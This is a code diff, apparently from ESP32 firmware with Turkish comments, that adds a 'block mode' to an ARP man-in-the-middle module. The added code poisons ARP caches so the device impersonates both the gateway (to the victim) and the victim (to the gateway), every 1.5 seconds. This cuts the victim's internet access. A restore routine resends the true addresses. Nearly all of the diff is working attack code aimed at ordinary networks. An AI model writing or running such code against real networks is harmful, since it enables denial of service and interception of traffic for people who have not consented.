@@ -417,8 +417,13 @@ void arp_mitm_get_stats(ArpMitmStats* out) {
     memcpy(out, &mitm_stats, sizeof(mitm_stats));
 }
 
+// Forward declaration
+void arp_block_loop_internal(void);
+
 void arp_mitm_loop(void) {
+    arp_block_loop_internal();  // Block modu tick'i
     if (!mitm_active) return;
+
 
     uint32_t now = millis();
 
@@ -493,3 +498,92 @@ void arp_mitm_loop(void) {
             mitm_pkt_seen, mitm_stats.packets_captured, mitm_stats.arp_sends);
     }
 }
+
+// ─────────────────────────────────────────────────────────────────────────────
+// BLOCK MODU — ARP zehirleme + paket drop (internet kesilir, iletilmez)
+// ─────────────────────────────────────────────────────────────────────────────
+
+static bool           block_active      = false;
+static ArpMitmConfig  block_cfg;
+static uint32_t       block_last_arp_ms = 0;
+#define BLOCK_ARP_INTERVAL_MS  1500
+
+void arp_block_start(const ArpMitmConfig& cfg) {
+    if (mitm_active) arp_mitm_stop();  // MITM aktifse önce durdur
+    if (block_active) arp_block_stop();
+
+    memcpy(&block_cfg, &cfg, sizeof(block_cfg));
+    WiFi.macAddress(mitm_src_mac);  // src MAC zaten global, yenile
+
+    block_last_arp_ms = 0;
+    block_active = true;
+
+    Serial.printf("[BLOCK] Started. Victim: %d.%d.%d.%d\n",
+        cfg.victim_ip[0], cfg.victim_ip[1], cfg.victim_ip[2], cfg.victim_ip[3]);
+
+    // İlk ARP zehirleme paketini hemen gönder
+    uint8_t frame[FRAME_LEN];
+    build_arp_reply(frame,
+                    mitm_src_mac,        block_cfg.gateway_ip,
+                    block_cfg.victim_mac, block_cfg.victim_ip);
+    esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+
+    build_arp_reply(frame,
+                    mitm_src_mac,         block_cfg.victim_ip,
+                    block_cfg.gateway_mac, block_cfg.gateway_ip);
+    esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+}
+
+void arp_block_stop(void) {
+    if (!block_active) return;
+    block_active = false;
+    arp_block_restore();
+    Serial.println("[BLOCK] Stopped. Restoring ARP cache...");
+}
+
+bool arp_block_is_active(void) { return block_active; }
+
+void arp_block_restore(void) {
+    // Hem hedefe hem gateway'e gerçek MAC'leri söyle
+    // 5 kez gönder, önbellekler hızlıca düzelsin
+    uint8_t frame[FRAME_LEN];
+    for (int i = 0; i < 5; i++) {
+        // Gateway'e: "Hedefin gerçek MAC'i bu"
+        build_arp_reply(frame,
+                        block_cfg.victim_mac,  block_cfg.victim_ip,
+                        block_cfg.gateway_mac, block_cfg.gateway_ip);
+        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+
+        // Hedefe: "Gateway'in gerçek MAC'i bu"
+        build_arp_reply(frame,
+                        block_cfg.gateway_mac, block_cfg.gateway_ip,
+                        block_cfg.victim_mac,  block_cfg.victim_ip);
+        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+
+        delay(80);
+    }
+    Serial.println("[BLOCK] ARP restore complete.");
+}
+
+// Block loop — arp_mitm_loop() içinden çağrılır
+void arp_block_loop_internal(void) {
+    if (!block_active) return;
+    uint32_t now = millis();
+    if (now - block_last_arp_ms >= BLOCK_ARP_INTERVAL_MS) {
+        block_last_arp_ms = now;
+        uint8_t frame[FRAME_LEN];
+
+        // Hedefe sürekli "Ben gateway'im" de → hedef internete çıkamaz
+        build_arp_reply(frame,
+                        mitm_src_mac,        block_cfg.gateway_ip,
+                        block_cfg.victim_mac, block_cfg.victim_ip);
+        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+
+        // Gateway'e sürekli "Ben hedefim" de → internetten gelen paket kaybolur
+        build_arp_reply(frame,
+                        mitm_src_mac,         block_cfg.victim_ip,
+                        block_cfg.gateway_mac, block_cfg.gateway_ip);
+        esp_wifi_internal_tx(WIFI_IF_STA, frame, FRAME_LEN);
+    }
+}
+
